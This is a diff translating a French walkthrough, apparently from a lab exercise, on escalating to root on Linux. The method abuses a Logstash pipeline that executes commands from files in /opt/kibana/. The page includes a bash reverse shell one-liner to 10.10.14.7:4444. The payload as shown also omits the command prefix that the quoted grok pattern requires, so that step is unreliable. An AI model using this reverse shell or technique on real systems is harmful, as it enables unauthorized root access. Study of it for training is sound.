@@ -2,11 +2,11 @@
 icon: clock
 ---
 
-# Tâches cron (Logstash) - Élévation de privilèges Linux
+# Cron Jobs (Logstash) - Linux Privilege Escalation
 
 ## Abusing Logstash
 
-On recherche tous les fichiers accessibles avec l'utilisateur `kibana` :
+Search for all accessible files with user `kibana`:
 
 ```bash
 find / -user kibana 2>/dev/null | grep -vE "usr|var|proc"
@@ -14,7 +14,7 @@ find / -user kibana 2>/dev/null | grep -vE "usr|var|proc"
 
 <figure><img src="../../.gitbook/assets/image (1190).png" alt="" width="563"><figcaption></figcaption></figure>
 
-En accédant à Logstash, on découvre trois fichiers de configuration :
+By accessing Logstash, we discover three configuration files:
 
 * `filter.conf`
 * `input.conf`
@@ -23,19 +23,19 @@ En accédant à Logstash, on découvre trois fichiers de configuration :
 <figure><img src="../../.gitbook/assets/image (1191).png" alt=""><figcaption></figcaption></figure>
 
 {% hint style="warning" %}
-En résumé, Logstash exécute une tâche cron qui vérifie toutes les 10 secondes si un fichier nommé `logstash_*` existe dans le répertoire `/opt/kibana/`. Si un fichier correspondant est trouvé et contient une commande avec un input spécifique, sous la forme :
+In summary, Logstash performs a cron job that checks every 10 seconds if a file named `logstash_*` exists in the `/opt/kibana/` directory. If a corresponding file is found and contains a command with a specific input, in the form:
 {% endhint %}
 
 `"message" => "Ejecutar\scomando\s:\s+%{GREEDYDATA:comando}"`
 
 <figure><img src="../../.gitbook/assets/image (1192).png" alt=""><figcaption></figcaption></figure>
 
-Pour exploiter cette vulnérabilité, on crée un fichier nommé `logstash_exec` dans le répertoire `/opt/kibana/` avec le contenu suivant :
+To exploit this vulnerability, a file named `logstash_exec` is created in the `/opt/kibana/` directory with the following content:
 
 ```bash
 bash -i >& /dev/tcp/10.10.14.7/4444 0>&1
 ```
 
-Ensuite, on écoute sur le port 4444, et on obtient un accès root.
+Then we listen to port 4444, and we get root access.
 
 <figure><img src="../../.gitbook/assets/image (1193).png" alt=""><figcaption></figcaption></figure>
